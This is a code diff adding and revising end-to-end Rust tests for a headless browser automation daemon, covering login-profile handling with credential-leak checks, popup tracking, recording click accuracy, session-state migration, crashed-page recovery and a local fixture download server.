+    let current_url = execute_command(&json!({ "id": "url", "action": "url" }), &mut state).await;
+    assert_success(&current_url);
+    assert!(get_data(&current_url)["url"]
+        .as_str()
+        .unwrap_or_default()
+        .contains("/replace-on-fill?step=2"));
+    let verify = execute_command(
+        &json!({
+            "id": "verify-replace-on-fill",
+            "action": "evaluate",
+            "script": "({ step: window.__replacementStep, user: document.querySelector('input[type=email]').value, pass: document.querySelector('input[type=password]').value, submitted: !!window.__submitted, filled: window.__filled })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&verify);
+    let result = &get_data(&verify)["result"];
+    assert_eq!(result["step"], "2");
+    assert_eq!(result["user"], "");
+    assert_eq!(result["pass"], "");
+    assert_eq!(result["submitted"], false);
+    assert_eq!(result["filled"]["user"], false);
+    assert_eq!(result["filled"]["pass"], false);
+
+    for (label, route, expected_error) in [
+        (
+            "navigation-disabled-aria",
+            "/aria-disabled-submit",
+            "Could not submit the login form; the submit control is disabled",
+        ),
+        (
+            "navigation-disabled-native",
+            "/disabled-submit",
+            "Could not find the submit button on the login page",
+        ),
+    ] {
+        let profile = unique_auth_profile_name(label);
+        assert_success(
+            &execute_command(
+                &json!({
+                    "id": "save-disabled",
+                    "action": "auth_save",
+                    "name": profile.clone(),
+                    "url": format!("{login_origin}{route}"),
+                    "username": "disabled-user-secret",
+                    "password": "disabled-password-secret",
+                }),
+                &mut state,
+            )
+            .await,
+        );
+        let login = execute_command(
+            &json!({
+                "id": "login-disabled",
+                "action": "auth_login",
+                "name": profile.clone(),
+                "timeout": 1000,
+            }),
+            &mut state,
+        )
+        .await;
+        assert_eq!(login["success"], false, "{label}: {login}");
+        assert_ne!(login["data"]["loggedIn"], true, "{label}: {login}");
+        let error = login["error"].as_str().unwrap_or_default();
+        assert_eq!(error, expected_error, "{label}");
+        for sentinel in ["disabled-user-secret", "disabled-password-secret"] {
+            assert!(
+                !error.contains(sentinel),
+                "{label} leaked {sentinel}: {error}"
+            );
+        }
+        let _ = execute_command(
+            &json!({ "id": "delete-disabled", "action": "auth_delete", "name": profile }),
+            &mut state,
+        )
+        .await;
+    }
+
+    let disable_profile = unique_auth_profile_name("navigation-disable-on-blur");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-disable-on-blur",
+                "action": "auth_save",
+                "name": disable_profile.clone(),
+                "url": format!("{login_origin}/disable-on-blur"),
+                "username": "disable-user@example.com",
+                "password": "disable-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let disable_login = execute_command(
+        &json!({
+            "id": "login-disable-on-blur",
+            "action": "auth_login",
+            "name": disable_profile.clone(),
+            "timeout": 5000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(disable_login["success"], false, "{disable_login}");
+    assert_ne!(disable_login["data"]["loggedIn"], true);
+    let error = disable_login["error"].as_str().unwrap_or_default();
+    assert_eq!(
+        error,
+        "Could not submit the login form; the submit control is disabled"
+    );
+    for sentinel in ["disable-user@example.com", "disable-password-secret"] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
+    let disable_verify = execute_command(
+        &json!({
+            "id": "verify-disable-on-blur",
+            "action": "evaluate",
+            "script": "({ disabledOnBlur: window.__disabledOnBlur, submitted: window.__submitted })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&disable_verify);
+    let result = &get_data(&disable_verify)["result"];
+    assert_eq!(
+        result["disabledOnBlur"], true,
+        "the password blur should disable the submit control"
+    );
+    assert_eq!(
+        result["submitted"], false,
+        "a disabled submit control must not submit"
+    );
+    let _ = execute_command(
+        &json!({ "id": "delete-disable-on-blur", "action": "auth_delete", "name": disable_profile }),
+        &mut state,
+    )
+    .await;
+
+    let blur_profile = unique_auth_profile_name("navigation-blur-commit");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-blur",
+                "action": "auth_save",
+                "name": blur_profile.clone(),
+                "url": format!("{login_origin}/blur-commit"),
+                "username": "blur-user@example.com",
+                "password": "blur-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let blur_login = execute_command(
+        &json!({ "id": "login-blur", "action": "auth_login", "name": blur_profile.clone() }),
+        &mut state,
+    )
+    .await;
+    assert_success(&blur_login);
+    let blur_verify = execute_command(
+        &json!({
+            "id": "verify-blur",
+            "action": "evaluate",
+            "script": "({ blurred: window.__passwordBlurred, submitted: window.__submitted, committedUser: window.__committedUser, submittedPass: window.__submittedPass })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&blur_verify);
+    let blur_result = &get_data(&blur_verify)["result"];
+    assert_eq!(blur_result["blurred"], true);
+    assert_eq!(blur_result["submitted"], true);
+    assert_eq!(blur_result["committedUser"], "blur-user@example.com");
+    assert_eq!(blur_result["submittedPass"], "blur-password-secret");
+    let _ = execute_command(
+        &json!({ "id": "delete-blur", "action": "auth_delete", "name": blur_profile }),
+        &mut state,
+    )
+    .await;
+
+    let nav_profile = unique_auth_profile_name("navigation-error");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-nav-error",
+                "action": "auth_save",
+                "name": nav_profile.clone(),
+                "url": "http://127.0.0.1:1/secret-path-sentinel?credential-query-sentinel=1",
+                "username": "navigation-error-user-secret",
+                "password": "navigation-error-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let nav_login = execute_command(
+        &json!({
+            "id": "login-nav-error",
+            "action": "auth_login",
+            "name": nav_profile.clone(),
+            "timeout": 2000,
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(nav_login["success"], false);
+    let error = nav_login["error"].as_str().unwrap_or_default();
+    assert_eq!(
+        error,
+        "Could not navigate to the login page; verify the credential URL is reachable"
+    );
+    for sentinel in [
+        "127.0.0.1",
+        "secret-path-sentinel",
+        "credential-query-sentinel",
+        "navigation-error-user-secret",
+        "navigation-error-password-secret",
+    ] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
+
+    let blank_profile = unique_auth_profile_name("navigation-selector");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "save-selector",
+                "action": "auth_save",
+                "name": blank_profile.clone(),
+                "url": format!("{login_origin}/blank"),
+                "username": "selector-user-secret",
+                "password": "selector-password-secret",
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let blank_login = execute_command(
+        &json!({
+            "id": "login-selector",
+            "action": "auth_login",
+            "name": blank_profile.clone(),
+            "timeout": 300,
+            "usernameSelector": "#secret-selector-sentinel",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(blank_login["success"], false);
+    let error = blank_login["error"].as_str().unwrap_or_default();
+    assert_eq!(error, "Could not find the username field on the login page");
+    for sentinel in [
+        "secret-selector-sentinel",
+        "selector-user-secret",
+        "selector-password-secret",
+    ] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
+
+    for profile in [
+        login_profile,
+        redirect_profile,
+        replacement_profile,
+        replace_on_fill_profile,
+        nav_profile,
+        blank_profile,
+    ] {
+        let _ = execute_command(
+            &json!({ "id": "delete", "action": "auth_delete", "name": profile }),
+            &mut state,
+        )
+        .await;
+    }
+    assert_success(&execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await);
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_auth_login_no_navigate_rejects_document_change_during_provider_resolution() {
+    use std::os::unix::fs::PermissionsExt;
+
+    let (login_origin, _login_server) = start_auth_login_origin_guard_server(None).await;
+    let plugin_dir = tempfile::tempdir().unwrap();
+    let plugin_path = plugin_dir.path().join("slow-credential-provider");
+    std::fs::write(
+        &plugin_path,
+        format!(
+            r#"#!/bin/sh
+cat >/dev/null
+sleep 2.5
+printf '%s' '{{"protocol":"agent-browser.plugin.v1","success":true,"credential":{{"username":"provider-user-secret","password":"provider-password-secret","url":"{login_origin}/reload-on-user"}}}}'
+"#
+        ),
+    )
+    .unwrap();
+    let mut permissions = std::fs::metadata(&plugin_path).unwrap().permissions();
+    permissions.set_mode(0o755);
+    std::fs::set_permissions(&plugin_path, permissions).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": format!("{login_origin}/reload-on-user"),
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let profile = unique_auth_profile_name("no-navigate-provider");
+
+    let login = execute_command(
+        &json!({
+            "id": "login",
+            "action": "auth_login",
+            "name": profile.clone(),
+            "noNavigate": true,
+            "timeout": 8000,
+            "credentialProvider": "mock",
+            "plugins": [{
+                "name": "mock",
+                "command": plugin_path.to_string_lossy(),
+                "capabilities": ["credential.read"]
+            }]
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(login["success"], false);
+    let error = login["error"].as_str().unwrap_or_default();
+    assert!(
+        error.contains("Login page changed during auth login"),
+        "unexpected error: {error}"
+    );
+    for sentinel in ["provider-user-secret", "provider-password-secret"] {
+        assert!(!error.contains(sentinel), "leaked {sentinel}: {error}");
+    }
+    let current_url = execute_command(&json!({ "id": "url", "action": "url" }), &mut state).await;
+    assert_success(&current_url);
+    assert!(get_data(&current_url)["url"]
+        .as_str()
+        .unwrap_or_default()
+        .contains("/reload-on-user?again=1"));
+    let verify = execute_command(
+        &json!({
+            "id": "verify",
+            "action": "evaluate",
+            "script": "({ user: document.querySelector('input[type=email]').value, pass: document.querySelector('input[type=password]').value, submitted: !!window.__submitted, filled: window.__filled })",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&verify);
+    let result = &get_data(&verify)["result"];
+    assert_eq!(result["user"], "");
+    assert_eq!(result["pass"], "");
+    assert_eq!(result["submitted"], false);
+    assert_eq!(result["filled"]["user"], false);
+    assert_eq!(result["filled"]["pass"], false);
+
+    let _ = execute_command(
+        &json!({ "id": "delete", "action": "auth_delete", "name": profile }),
         &mut state,
     )
     .await;
@@ -15751,18 +17958,16 @@ async fn e2e_stream_url_tracks_active_main_frame_navigation_categories() {
         .expect("background tab should navigate");
     expect_no_stream_url(&mut ws, tokio::time::Duration::from_millis(500)).await;
 
-    state
-        .browser
-        .as_ref()
-        .expect("browser should exist")
-        .client
-        .send_command(
-            "Target.createTarget",
-            Some(json!({ "url": format!("{base_url}/external") })),
-            None,
-        )
-        .await
-        .expect("external tab should open");
+    let resp = execute_command(
+        &json!({
+            "id": "popup-open",
+            "action": "evaluate",
+            "script": format!("window.open('{base_url}/external'); 1")
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
     tokio::time::sleep(tokio::time::Duration::from_millis(300)).await;
 
     let resp = execute_command(&json!({ "id": "10", "action": "url" }), &mut state).await;
@@ -18173,6 +20378,103 @@ async fn e2e_recording_mobile_emulation_uses_device_pixel_ratio() {
     assert_success(&resp);
 }
 
+#[tokio::test]
+#[ignore]
+async fn e2e_recording_keeps_clicks_on_target_at_emulated_scale() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "viewport", "width": 390, "height": 844, "deviceScaleFactor": 2.0 }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({
+            "id": "3",
+            "action": "navigate",
+            "url": "data:text/html,<meta name=viewport content='width=device-width,initial-scale=1'><button id=b style='position:absolute;left:250px;top:700px;width:120px;height:60px'>Target</button><script>window.hits=[];addEventListener('pointerdown',e=>hits.push({x:e.clientX,y:e.clientY,target:e.target.id||e.target.tagName}))</script>",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "4", "action": "click", "selector": "#b" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let rec_path = std::env::temp_dir().join(format!(
+        "ab-e2e-rec-click-scale-{}-{}.webm",
+        std::process::id(),
+        uuid::Uuid::new_v4()
+    ));
+    let resp = execute_command(
+        &json!({ "id": "5", "action": "recording_start", "path": rec_path.to_string_lossy() }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    tokio::time::sleep(tokio::time::Duration::from_millis(500)).await;
+
+    let resp = execute_command(
+        &json!({ "id": "6", "action": "click", "selector": "#b" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "7", "action": "recording_stop" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let stop_data = get_data(&resp);
+    assert_eq!(stop_data["capture"], "screenshots", "{stop_data}");
+
+    let resp = execute_command(
+        &json!({ "id": "8", "action": "click", "selector": "#b" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "9", "action": "evaluate", "script": "JSON.stringify(window.hits)" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let hits: Vec<Value> =
+        serde_json::from_str(get_data(&resp)["result"].as_str().unwrap()).unwrap();
+
+    let _ = std::fs::remove_file(&rec_path);
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+
+    assert_eq!(hits.len(), 3, "before, during, and after: {hits:?}");
+    for (hit, phase) in hits.iter().zip(["before", "during", "after"]) {
+        assert_eq!(
+            (hit["x"].as_f64(), hit["y"].as_f64(), hit["target"].as_str()),
+            (Some(310.0), Some(730.0), Some("b")),
+            "click {phase} recording missed target: {hits:?}"
+        );
+    }
+}
+
 /// Verify that an output path without an extension is rejected before the
 /// recording context exists: no new tab, no file, nothing to stop.
 #[tokio::test]
@@ -19686,17 +21988,75 @@ async fn e2e_session_name_auto_restores_cookies() {
     }
 
     // Clean up auto-saved state files
-    let sessions_dir = std::env::home_dir()
-        .unwrap()
-        .join(".agent-browser")
-        .join("sessions");
-    if let Ok(entries) = std::fs::read_dir(&sessions_dir) {
-        for entry in entries.flatten() {
-            let fname = entry.file_name().to_string_lossy().to_string();
-            if fname.starts_with(&format!("{}-", session_name)) {
-                let _ = std::fs::remove_file(entry.path());
-            }
-        }
+    cleanup_restore_state_files(&session_name);
+}
+
+#[cfg(not(windows))]
+#[tokio::test]
+#[ignore]
+async fn e2e_ambiguous_legacy_state_is_skipped_and_migrated_to_v2_on_close() {
+    let (_env, _home) = isolated_restore_home();
+    let sessions = super::state::get_sessions_dir();
+    std::fs::create_dir_all(&sessions).unwrap();
+    let ambiguous = sessions.join("my-session-default.json");
+    let original = r#"{"cookies":[{"name":"legacy","value":"secret","domain":".example.com","path":"/","expires":2000000000,"size":12,"httpOnly":false,"secure":false,"session":false,"sameSite":"Lax"}],"origins":[]}"#;
+    std::fs::write(&ambiguous, original).unwrap();
+
+    for key in ["my", "my-session"] {
+        let mut state = DaemonState::new();
+        let response = execute_command(
+            &json!({
+                "id": "launch", "action": "launch", "headless": true,
+                "settings": { "restore-key": key }
+            }),
+            &mut state,
+        )
+        .await;
+        assert_success(&response);
+        assert_eq!(state.restore_status, "skipped_ambiguous");
+        assert!(state
+            .restore_status_detail
+            .as_deref()
+            .unwrap()
+            .contains(ambiguous.to_str().unwrap()));
+        let cookies = execute_command(
+            &json!({ "id": "cookies", "action": "cookies_get" }),
+            &mut state,
+        )
+        .await;
+        assert_success(&cookies);
+        assert!(get_data(&cookies)["cookies"].as_array().unwrap().is_empty());
+
+        let close = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+        assert_success(&close);
+        assert_eq!(get_data(&close)["restoreStatus"], "skipped_ambiguous");
+        assert_eq!(get_data(&close)["saveStatus"], "saved");
+        let saved_path = std::path::Path::new(get_data(&close)["statePath"].as_str().unwrap());
+        assert!(saved_path.is_file());
+        assert!(saved_path
+            .file_name()
+            .unwrap()
+            .to_string_lossy()
+            .starts_with(&format!("v2@.{key}.")));
+        assert_eq!(std::fs::read_to_string(&ambiguous).unwrap(), original);
+
+        let mut reopened = DaemonState::new();
+        let response = execute_command(
+            &json!({
+                "id": "reopen", "action": "launch", "headless": true,
+                "settings": { "restore-key": key }
+            }),
+            &mut reopened,
+        )
+        .await;
+        assert_success(&response);
+        assert_eq!(reopened.restore_status, "loaded");
+        let close = execute_command(
+            &json!({ "id": "close-reopened", "action": "close" }),
+            &mut reopened,
+        )
+        .await;
+        assert_success(&close);
     }
 }
 
@@ -21589,22 +23949,28 @@ async fn e2e_a11y_preserves_nested_frame_sessions_across_tab_switches() {
     .await;
     assert_frame_violations(&resp);
 
-    // Simulate a popup created outside the tab commands. Target lifecycle
-    // events must move active iframe scoping to the popup and back when it is
-    // externally closed.
+    // Open a popup from the active page without a tab command. Target
+    // lifecycle events must move active iframe scoping to the popup and back
+    // when it is externally closed.
     let browser_client = state.browser.as_ref().unwrap().client.clone();
-    let created = browser_client
-        .send_command(
-            "Target.createTarget",
-            Some(json!({
-                "url": format!("http://localhost:{port}/background")
-            })),
-            None,
-        )
-        .await
-        .unwrap();
-    let external_target_id = created["targetId"].as_str().unwrap().to_string();
+    let resp = execute_command(
+        &json!({
+            "id": "popup-open",
+            "action": "evaluate",
+            "script": format!("window.open('http://localhost:{port}/background'); 1")
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
     tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    let external_target_id = state
+        .browser
+        .as_ref()
+        .unwrap()
+        .active_target_id()
+        .unwrap()
+        .to_string();
     let resp = execute_command(
         &json!({ "id": "external-open", "action": "tab_list" }),
         &mut state,
@@ -22100,6 +24466,84 @@ async fn e2e_auto_attached_foreign_tab_does_not_steal_pinned_tab() {
 
     let resp = execute_command(&json!({ "id": "host-99", "action": "close" }), &mut host).await;
     assert_success(&resp);
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_discovered_popup_following_resets_old_refs() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let (page, server) = start_raw_http_server(html_response(concat!(
+        "<!doctype html><input id='name' aria-label='Name'>",
+        "<a href='/click-popup' target='_blank'>Open tab</a>",
+        "<script>document.querySelector('#name').addEventListener('input', ",
+        "() => window.open('/background-popup'), {once: true})</script>"
+    )))
+    .await;
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": page }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let initial_url = get_data(&resp)["url"].clone();
+
+    let resp = execute_command(&json!({ "id": "3", "action": "snapshot" }), &mut state).await;
+    assert_success(&resp);
+    let snapshot = get_data(&resp)["snapshot"].as_str().unwrap();
+    assert!(snapshot.contains("ref=e1"));
+    assert!(snapshot.contains("ref=e2"));
+
+    let resp = execute_command(
+        &json!({ "id": "4", "action": "type", "selector": "e1", "text": "hello world" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let warning = resp["warning"].as_str().unwrap_or_default();
+    assert_eq!(
+        warning,
+        "New tab t2 opened in the background. Switch to it with `tab t2`."
+    );
+
+    let resp = execute_command(&json!({ "id": "5", "action": "url" }), &mut state).await;
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["url"], initial_url);
+    state
+        .browser
+        .as_ref()
+        .unwrap()
+        .bring_to_front()
+        .await
+        .unwrap();
+
+    let resp = execute_command(
+        &json!({ "id": "6", "action": "click", "selector": "e2" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let resp = execute_command(&json!({ "id": "7", "action": "url" }), &mut state).await;
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["url"], format!("{page}/click-popup"));
+
+    let resp = execute_command(
+        &json!({ "id": "8", "action": "click", "selector": "e1" }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(resp["success"], false);
+    assert_eq!(resp["error"], "Unknown ref: e1");
+
+    let resp = execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+    server.abort();
 }
 
 // SCRATCH (finding #3): explicit agent commands must still end up active
@@ -22870,15 +25314,18 @@ async fn e2e_diagnostics_between_wedge_strikes_keep_the_strike() {
 async fn e2e_responsive_probe_clears_an_earlier_strike() {
     let mut state = DaemonState::new();
     launch_wedge_session(&mut state).await;
-    // Blocks past the CDP timeout and the probe, then yields.
+    let cdp_ms = crate::native::cdp::client::cdp_command_timeout().as_millis() as u64;
+    let probe_ms = crate::native::browser::renderer_probe_timeout_ms();
+    let extra_ms = (cdp_ms / 10).clamp(400, 3_000);
+    let busy_ms = cdp_ms + probe_ms + extra_ms;
     let resp = execute_command(
         &json!({ "id": "3", "action": "evaluate",
-                 "script": "const t = Date.now() + 36000; while (Date.now() < t) {}" }),
+                 "script": format!("const t = Date.now() + {busy_ms}; while (Date.now() < t) {{}}") }),
         &mut state,
     )
     .await;
     assert_eq!(resp["data"]["replaced"], false, "first strike: {}", resp);
-    tokio::time::sleep(std::time::Duration::from_secs(4)).await;
+    tokio::time::sleep(std::time::Duration::from_millis(extra_ms + 1_000)).await;
     // Times out while the renderer answers.
     let resp = execute_command(
         &json!({ "id": "4", "action": "evaluate", "script": "new Promise(() => {})" }),
@@ -22960,6 +25407,101 @@ async fn e2e_wedged_page_replacement_keeps_session_network_controls() {
     server.abort();
 }
 
+async fn crash_active_page(state: &DaemonState) -> String {
+    let mgr = state.browser.as_ref().unwrap();
+    let client = mgr.client.clone();
+    let session_id = mgr.active_session_id().unwrap().to_string();
+    let running = {
+        let (client, session_id) = (client.clone(), session_id.clone());
+        tokio::spawn(async move {
+            client
+                .send_command(
+                    "Runtime.evaluate",
+                    Some(json!({ "expression": "new Promise(() => {})", "awaitPromise": true })),
+                    Some(&session_id),
+                )
+                .await
+        })
+    };
+    client
+        .send_command(
+            "Runtime.evaluate",
+            Some(json!({ "expression": "1" })),
+            Some(&session_id),
+        )
+        .await
+        .unwrap();
+    client
+        .send_command_no_wait("Page.crash", None, Some(&session_id))
+        .await
+        .unwrap();
+    tokio::time::timeout(std::time::Duration::from_secs(10), running)
+        .await
+        .expect("a command pending on a crashed page must fail at once")
+        .unwrap()
+        .unwrap_err()
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_crashed_page_fails_at_once_and_loads_again() {
+    let url = "data:text/html,<title>live</title><button>Live</button>";
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    for recovery in ["reload", "navigate"] {
+        let resp = execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": url }),
+            &mut state,
+        )
+        .await;
+        assert_success(&resp);
+        let error = crash_active_page(&state).await;
+        assert!(error.contains("Target crashed"), "{recovery}: {error}");
+
+        for action in [
+            json!({ "id": "3", "action": "snapshot" }),
+            json!({ "id": "4", "action": "evaluate", "script": "1" }),
+            json!({ "id": "5", "action": "click", "selector": "button" }),
+        ] {
+            let started = std::time::Instant::now();
+            let resp = execute_command(&action, &mut state).await;
+            assert_eq!(resp["success"], false, "{recovery}: {resp}");
+            assert!(
+                resp["error"].as_str().unwrap().contains("Target crashed"),
+                "{recovery}: {resp}"
+            );
+            assert!(
+                started.elapsed() < std::time::Duration::from_secs(5),
+                "{recovery}: {action} took {:?}",
+                started.elapsed()
+            );
+        }
+
+        let resp = execute_command(
+            &json!({ "id": "6", "action": recovery, "url": url }),
+            &mut state,
+        )
+        .await;
+        assert_success(&resp);
+        let resp = execute_command(
+            &json!({ "id": "7", "action": "evaluate", "script": "document.title" }),
+            &mut state,
+        )
+        .await;
+        assert_success(&resp);
+        assert_eq!(get_data(&resp)["result"], "live", "{recovery}");
+    }
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
 #[tokio::test]
 #[ignore]
 async fn e2e_dialog_blocked_tab_is_not_treated_as_wedged() {
@@ -23038,11 +25580,14 @@ async fn e2e_slow_finite_script_keeps_its_tab() {
         .unwrap()
         .to_string();
 
-    // Busy for longer than the CDP timeout plus the probe, then yields.
+    let cdp_ms = crate::native::cdp::client::cdp_command_timeout().as_millis() as u64;
+    let probe_ms = crate::native::browser::renderer_probe_timeout_ms();
+    let extra_ms = (cdp_ms / 10).clamp(400, 3_000);
+    let busy_ms = cdp_ms + probe_ms + extra_ms;
     let resp = execute_command(
         &json!({
             "id": "3", "action": "evaluate",
-            "script": "const t = Date.now(); while (Date.now() - t < 36000) {}",
+            "script": format!("const t = Date.now(); while (Date.now() - t < {busy_ms}) {{}}"),
         }),
         &mut state,
     )
@@ -23116,6 +25661,745 @@ async fn e2e_wait_download_claims_a_finished_download_and_moves_it() {
     assert_eq!(resp["success"], false, "a download is claimed only once");
 
     execute_command(&json!({ "id": "6", "action": "close" }), &mut state).await;
+}
+
+/// A fixture site that records every request path it answers and serves a
+/// click-to-download page plus a valid one-page PDF.
+struct E2eFixtureSite {
+    origin: String,
+    hits: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl E2eFixtureSite {
+    fn hits(&self, path: &str) -> usize {
+        self.hits
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|recorded| recorded.as_str() == path)
+            .count()
+    }
+}
+
+/// A minimal one-page PDF with a valid cross-reference table.
+fn e2e_pdf_bytes() -> Vec<u8> {
+    let content = b"BT /F1 24 Tf 40 100 Td (Hello PDF) Tj ET\n";
+    let mut stream = format!("<< /Length {} >>\nstream\n", content.len()).into_bytes();
+    stream.extend_from_slice(content);
+    stream.extend_from_slice(b"endstream");
+    let objects = vec![
+        b"<< /Type /Catalog /Pages 2 0 R >>".to_vec(),
+        b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>".to_vec(),
+        b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 240 200] /Contents 4 0 R \
+          /Resources << /Font << /F1 5 0 R >> >> >>"
+            .to_vec(),
+        stream,
+        b"<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>".to_vec(),
+    ];
+
+    let mut pdf = b"%PDF-1.4\n".to_vec();
+    let mut offsets = Vec::new();
+    for (index, object) in objects.iter().enumerate() {
+        offsets.push(pdf.len());
+        pdf.extend_from_slice(format!("{} 0 obj\n", index + 1).as_bytes());
+        pdf.extend_from_slice(object);
+        pdf.extend_from_slice(b"\nendobj\n");
+    }
+    let xref = pdf.len();
+    pdf.extend_from_slice(format!("xref\n0 {}\n", objects.len() + 1).as_bytes());
+    pdf.extend_from_slice(b"0000000000 65535 f \n");
+    for offset in offsets {
+        pdf.extend_from_slice(format!("{offset:010} 00000 n \n").as_bytes());
+    }
+    pdf.extend_from_slice(
+        format!(
+            "trailer\n<< /Size {} /Root 1 0 R >>\nstartxref\n{}\n%%EOF\n",
+            objects.len() + 1,
+            xref
+        )
+        .as_bytes(),
+    );
+    pdf
+}
+
+async fn e2e_fixture_site() -> E2eFixtureSite {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let hits = Arc::new(Mutex::new(Vec::<String>::new()));
+    let recorded = hits.clone();
+    let html = concat!(
+        "<!doctype html><title>fixture</title>",
+        "<a id=\"d\" href=\"/file.txt\" download=\"file.txt\">get</a>",
+        "<a id=\"p\" href=\"/cat.pdf\">pdf</a>",
+        "<a id=\"u\" href=\"/unmocked.txt\" download=\"unmocked.txt\">other</a>",
+        "<button id=\"o\">open</button>",
+        "<span id=\"s\">idle</span>",
+        "<script>",
+        "document.getElementById('d').addEventListener('click', function () {",
+        "  fetch('/ping').then(function () {",
+        "    document.getElementById('s').textContent = 'online';",
+        "  }, function () {",
+        "    document.getElementById('s').textContent = 'fetch failed';",
+        "  });",
+        "});",
+        // A page the agent opens from script: it is a tab of its own, and it
+        // needs its own offline state (#2882).
+        "document.getElementById('o').addEventListener('click', function () {",
+        "  window.open('about:blank');",
+        "});",
+        "</script>"
+    )
+    .to_string();
+    let pdf = e2e_pdf_bytes();
+    let server = tokio::spawn(async move {
+        while let Ok((mut stream, _)) = listener.accept().await {
+            let recorded = recorded.clone();
+            let html = html.clone();
+            let pdf = pdf.clone();
+            tokio::spawn(async move {
+                let request = read_http_request(&mut stream).await;
+                let Some(path) = request
+                    .lines()
+                    .next()
+                    .and_then(|line| line.split_whitespace().nth(1))
+                    .map(str::to_string)
+                else {
+                    return;
+                };
+                recorded.lock().unwrap().push(path.clone());
+                let response: Vec<u8> = if path == "/" || path == "/index.html" {
+                    http_response("200 OK", "Content-Type: text/html\r\n", &html).into_bytes()
+                } else if path == "/cat.pdf" {
+                    let mut head = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/pdf\r\n\
+                         Content-Length: {}\r\nConnection: close\r\n\r\n",
+                        pdf.len()
+                    )
+                    .into_bytes();
+                    head.extend_from_slice(&pdf);
+                    head
+                } else if path == "/file.txt" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "secret-bytes\n")
+                        .into_bytes()
+                } else if path == "/unmocked.txt" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "unmocked-bytes\n")
+                        .into_bytes()
+                } else if path == "/popup.html" {
+                    http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\n",
+                        "<!doctype html><title>popup</title>\
+                         <a id=\"d\" href=\"/file.txt\" download=\"file.txt\">get</a>",
+                    )
+                    .into_bytes()
+                } else if path == "/ping" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "pong").into_bytes()
+                } else {
+                    http_response("404 Not Found", "Content-Type: text/plain\r\n", "missing")
+                        .into_bytes()
+                };
+                let _ = stream.write_all(&response).await;
+            });
+        }
